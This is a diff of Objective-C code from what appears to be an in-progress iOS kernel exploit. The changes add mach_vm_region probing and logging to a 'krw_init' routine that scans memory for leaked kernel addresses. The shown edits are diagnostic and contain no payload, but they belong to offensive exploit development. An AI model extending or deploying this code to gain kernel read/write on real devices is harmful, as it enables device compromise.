@@ -3,6 +3,7 @@
 #import <UIKit/UIKit.h>
 #include <errno.h>
 #include <mach/mach.h>
+#include <mach/mach_vm.h>
 #include <stdarg.h>
 #include <stdbool.h>
 #include <stdint.h>
@@ -1608,27 +1609,52 @@ int krw_init(void) {
                      (unsigned long long)gLastWords[2], (unsigned long long)gLastWords[3],
                      (unsigned long long)gLastWords[4], (unsigned long long)gLastWords[5]);
 
-        /* --- HIPOTEZ TESTI BASLANGICI --- */
+        /* --- HIPOTEZ TESTI --- */
         uint64_t w2 = gLastWords[2];
         uint64_t hypotheticalAddr = ga + w2;
         uintptr_t baseAddr = (uintptr_t)base;
         uintptr_t baseEnd = baseAddr + (uintptr_t)alloc;
-        BOOL isInside = (baseAddr != 0 && alloc > 0 &&
-                         hypotheticalAddr >= baseAddr &&
-                         hypotheticalAddr < baseEnd) ? YES : NO;
 
-        if (strcmp(var.tag, "BGRA_128x128_8k") == 0 || strcmp(var.tag, "RGBA_256x64_8k") == 0) {
-            observer_log(@"[Hypothesis] Var=%s | w2=0x%llx | Shared_w2_Check=TRUE",
-                         var.tag, (unsigned long long)w2);
+        BOOL w2Inside = (baseAddr != 0 && alloc > 0 &&
+                         w2 >= baseAddr && w2 < baseEnd) ? YES : NO;
+        BOOL hypoInside = (baseAddr != 0 && alloc > 0 &&
+                           hypotheticalAddr >= baseAddr &&
+                           hypotheticalAddr < baseEnd) ? YES : NO;
+
+        mach_vm_address_t regionAddr = (mach_vm_address_t)w2;
+        mach_vm_size_t regionSize = 0;
+        vm_region_basic_info_data_64_t regionInfo;
+        memset(&regionInfo, 0, sizeof(regionInfo));
+        mach_msg_type_number_t infoCnt = VM_REGION_BASIC_INFO_COUNT_64;
+        mach_port_t objName = MACH_PORT_NULL;
+
+        kern_return_t vmKr = mach_vm_region(mach_task_self(),
+                                            &regionAddr,
+                                            &regionSize,
+                                            VM_REGION_BASIC_INFO_64,
+                                            (vm_region_info_t)&regionInfo,
+                                            &infoCnt,
+                                            &objName);
+        if (objName != MACH_PORT_NULL) mach_port_deallocate(mach_task_self(), objName);
+
+        if (vmKr == KERN_SUCCESS) {
+            int64_t offsetFromEnd = (int64_t)w2 - (int64_t)baseEnd;
+            observer_log(@"[W2_VM] regionAddr=0x%llx | size=0x%llx | prot=%d | offsetFromEnd=%lld",
+                         (unsigned long long)regionAddr,
+                         (unsigned long long)regionSize,
+                         (int)regionInfo.protection,
+                         (long long)offsetFromEnd);
+        } else {
+            observer_log(@"[W2_VM] mach_vm_region failed (kr=0x%x)", vmKr);
         }
 
-        observer_log(@"[Hypothesis_Test] Var=%s | Ga=0x%llx | w2=0x%llx | HypoAddr=0x%llx | Inside_Alloc=%d",
+        uint64_t w2Cand = extract_kva_candidate(w2);
+        observer_log(@"[Hypothesis_Test] Var=%s | w2=0x%llx | HypoAddr=0x%llx | w2_cand=0x%llx | w2Inside=%d",
                      var.tag ? var.tag : "unknown",
-                     (unsigned long long)ga,
                      (unsigned long long)w2,
                      (unsigned long long)hypotheticalAddr,
-                     isInside ? 1 : 0);
-        /* --- HIPOTEZ TESTI BITISI --- */
+                     (unsigned long long)w2Cand,
+                     w2Inside ? 1 : 0);
 
         if (cand != 0 && foundKva == 0) foundKva = cand;
 
@@ -1644,16 +1670,14 @@ int krw_init(void) {
             uint64_t pattern = 0x4142434445464748ULL;
             memcpy(base, &pattern, sizeof(pattern));
 
-            if (isInside) {
+            if (hypoInside) {
                 uint64_t scannedKva = scan_window_deltas(tmpBuf, base, alloc, span);
                 if (foundKva == 0 && scannedKva != 0) foundKva = scannedKva;
                 uint64_t bndKva = scan_boundary_neighbors(tmpBuf, base, alloc, span);
                 if (foundKva == 0 && bndKva != 0) foundKva = bndKva;
             } else {
-                observer_log(@"[Hypothesis_Test] Skip Scan: HypoAddr 0x%llx is OUTSIDE alloc bounds (0x%llx..0x%llx).",
-                             (unsigned long long)hypotheticalAddr,
-                             (unsigned long long)baseAddr,
-                             (unsigned long long)baseEnd);
+                observer_log(@"[Hypothesis_Test] Skip Scan: HypoAddr 0x%llx is OUTSIDE alloc bounds.",
+                             (unsigned long long)hypotheticalAddr);
             }
         }
 
